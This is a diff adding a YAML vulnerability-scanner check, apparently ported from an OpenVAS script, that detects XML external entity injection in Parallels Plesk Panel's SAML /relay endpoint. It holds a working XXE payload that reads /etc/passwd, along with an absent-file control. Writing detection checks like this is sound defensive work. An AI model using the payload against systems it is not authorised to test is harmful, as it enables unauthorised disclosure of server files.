@@ -1,0 +1,117 @@
+# Parallels Plesk Panel — XML external entity injection in the SAML relay endpoint
+#
+# The /relay endpoint of Plesk Panel (10.4.4 and earlier, 11.x up to 1.0.9) parses the base64 SAMLRequest form
+# field with external entities enabled, so a request declaring a file entity inside the saml:Issuer element makes
+# the panel return the content of that file.
+#
+# Detection (QoD 75, read-only): POST /relay with a SAMLRequest whose DOCTYPE declares an entity for /etc/passwd
+# and uses it in saml:Issuer; the reply must carry a "root:...:0:0:" line. Control: the same request pointing at a
+# random absent file must not return it, so a server that answers every request alike is not reported. The file
+# content is never put in the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_plesk_xxe_06_13.nasl (GPL-2.0-only).
+# Improvement over the NASL: a line-anchored match and an absent-file control.
+uid: f2861766-3b79-457f-b39b-cb4bc7191912
+name: "Parallels Plesk Panel /relay SAML XML external entity file disclosure"
+description: |
+  Tests Parallels Plesk Panel (10.4.4 and earlier, 11.x up to 1.0.9) for XML external entity injection in the
+  SAMLRequest field of /relay.
+
+  The feed posts a base64 SAMLRequest whose DOCTYPE declares an external entity for /etc/passwd and references it
+  in the saml:Issuer element, and requires a root account line in the reply. The same request pointing at a
+  random absent file must not return it, so a server that answers every request alike is not reported. Only the
+  presence of the root entry is checked; the file content is not recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [plesk, xxe, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2014/gb_plesk_xxe_06_13.nasl (GPL-2.0-only)
+  - "https://www.plesk.com/"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let build = |f| {
+        let x = "<?xml version=\"1.0\" encoding=\"UTF-8\" standalone=\"yes\"?><!DOCTYPE doc [ <!ENTITY xxe SYSTEM \"file:///" + f + "\"> ] >"
+          + "<samlp:AuthnRequest xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\" ID=\"" + rand_hex(21) + "\" Version=\"2.0\">"
+          + "<saml:Issuer>&xxe;</saml:Issuer></samlp:AuthnRequest>";
+        let e = base64_encode(x);
+        e = str_replace(e, "+", "%2B");
+        e = str_replace(e, "/", "%2F");
+        e = str_replace(e, "=", "%3D");
+        "SAMLRequest=" + e + "&response_url=http://noctis.invalid&RelayState=bm9jdGlz&RefererScheme=https&RefererPort=443"
+      };
+      #{ probe: build.call("etc/passwd"), ctl: build.call("etc/noctis-absent-" + rand_hex(6)) }
+    store_as: b
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: relay
+    action: http_request
+    method: POST
+    path: "/relay"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{b.probe}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: probe-check
+    action: script
+    code: |
+      let x = if type_of(probe.body) == "string" { probe.body } else { "" };
+      probe.status > 0 && ereg("(?m)root:[^\\r\\n]*:0:0:", x)
+    store_as: hit
+
+  - id: control
+    action: http_request
+    method: POST
+    path: "/relay"
+    port: "{{port}}"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "{{b.ctl}}"
+    condition: "hit"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: verdict
+    action: script
+    code: |
+      let x = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      #{ ok: hit && ctrl.status > 0 && !ereg("(?m)root:[^\\r\\n]*:0:0:", x) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Parallels Plesk Panel /relay SAML XML external entity file disclosure"
+        description: "A SAMLRequest posted to /relay with an external entity for /etc/passwd returned a root account line, while the same request for an absent file did not: the panel resolves external entities, so files readable by the web service can be disclosed."
+        remediation: "Update Parallels Plesk Panel to a release that disables external entities in the SAML relay, and do not expose the panel to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /relay with a SAMLRequest declaring an external entity for /etc/passwd returned a root account entry; the same request for an absent file did not"
+      stop: true
